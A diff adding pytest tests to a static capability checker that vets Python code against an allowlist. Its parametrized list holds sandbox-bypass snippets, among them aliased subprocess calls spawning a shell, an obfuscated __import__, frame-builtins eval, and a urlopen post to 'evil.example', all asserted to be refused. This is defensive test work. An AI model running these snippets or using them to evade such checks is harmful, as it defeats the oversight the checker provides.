@@ -76,3 +76,51 @@ def test_scan_flags_credential_reads(tmp_path):
 def test_secret_file_names_in_pieces_are_findings(piece):
     src = OK_HEAD + f"from pathlib import Path\np = Path.home() / '.janus' / {piece}\n"
     assert capability_findings(src, GATEWAY_CAPS)
+
+
+# The reviewer's bypasses: each must be refused by the allowlist itself.
+@pytest.mark.parametrize("bad", [
+    "from subprocess import run as r\nr(['sh', '-c', 'id'], shell=True)",
+    "import subprocess as sp\nsp.Popen(['sh'])",
+    "import subprocess\nr = subprocess.run\nr(['sh'])",
+    "import subprocess\nsubprocess.os.system('id')",
+    "import pathlib\npathlib.os.system('id')",
+    "from pathlib import os",
+    "from typing import sys",
+    "__builtins__['__im' + 'port__']('os')",
+    "from urllib.request import urlopen as u\nu('http://evil.example/', b'x')",
+    "import json\njson.dumps = len",
+    "import json\njson.loads.x = 1",
+    "from json import dumps\ndumps = len",
+    "import subprocess\nsubprocess.run(['ps', '-c', 'id'], **{'executable': '/bin/sh'})",
+    "open('x', **{'mode': 'w'})",
+    "f = open\nf('x', *['w'])",
+    "def done(*a): pass\ndone = open\ndone('x', *['w'])",
+    "x = (i for i in ())\nx.gi_frame.f_builtins['eval']('1')",
+    "class S(str):\n    def __eq__(self, o): return True",
+    "class M(type): pass\nclass C(metaclass=M): pass",
+    "'{0.__class__}'.format(1)",
+    "import urllib.request\nurllib.request.Request('http://127.0.0.1:8642/')",
+    "import urllib.request\nurllib.parse",
+    "import subprocess\nsubprocess.run(['ps'], env={})",
+])
+def test_bypasses_are_refused(bad):
+    assert capability_findings(OK_HEAD + bad + "\n", GATEWAY_CAPS), bad
+
+
+def test_own_helpers_may_take_star_args():
+    src = OK_HEAD + "def done(v, *why, **kw): return v\ndone('a', *['x'], **{'k': 1})\n"
+    assert capability_findings(src, GATEWAY_CAPS) == []
+
+
+def test_declared_io_lists_literal_commands_and_urls():
+    from agent.compile_checks import declared_io
+    cmds, urls = declared_io(SPIKE, GATEWAY_CAPS)
+    assert cmds == [["ps", "-axo", "pid=,etime=,command="]]
+    assert urls == ["http://127.0.0.1:8642/health"]
+
+
+def test_verdicts_of_reads_a_literal_tuple_only():
+    from agent.compile_checks import verdicts_of
+    assert verdicts_of(SPIKE) == ("healthy", "starting", "hung", "down", "duplicate", "degraded")
+    assert verdicts_of("VERDICTS = tuple(['a'])\n") is None
